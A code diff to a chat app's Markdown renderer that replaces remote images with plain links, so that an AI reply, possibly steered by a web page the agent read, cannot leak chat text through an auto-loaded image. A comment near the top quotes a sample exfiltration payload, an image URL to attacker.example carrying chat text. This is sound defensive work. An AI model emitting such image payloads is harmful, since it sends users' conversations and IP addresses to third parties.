@@ -31,7 +31,34 @@ const marked = new Marked({
   }
 })
 
+// Never auto-load images from other sites. A reply (or a web page the agent read) could include
+// ![](https://attacker.example/?q=<chat text>), and loading it would leak the chat and your IP without a
+// click. Same-origin, data: and blob: images still render; anything else becomes a tap-to-open link.
+// The CSP (img-src 'self' data: blob:) blocks them too; this keeps the reply readable.
+const localImage = (src: string) => (src.startsWith('/') && !src.startsWith('//')) || /^(data:image\/|blob:)/i.test(src)
+
 DOMPurify.addHook('afterSanitizeAttributes', node => {
+  if (node.tagName === 'IMG') {
+    const src = node.getAttribute('src') || ''
+    if (!localImage(src)) {
+      const link = node.ownerDocument.createElement('a')
+      let label = 'Image'
+      try {
+        label = `Image: ${new URL(src).host}`
+      } catch {
+        /* not a URL: no link target */
+      }
+      link.textContent = `🖼 ${label}${node.getAttribute('alt') ? ` (${node.getAttribute('alt')})` : ''}`
+      if (/^https?:\/\//i.test(src)) {
+        link.setAttribute('href', src)
+        link.setAttribute('target', '_blank')
+        link.setAttribute('rel', 'noopener noreferrer')
+      }
+      link.className = 'remote-img'
+      node.replaceWith(link)
+    }
+    return
+  }
   if (node.tagName === 'A') {
     node.setAttribute('target', '_blank')
     node.setAttribute('rel', 'noopener noreferrer')
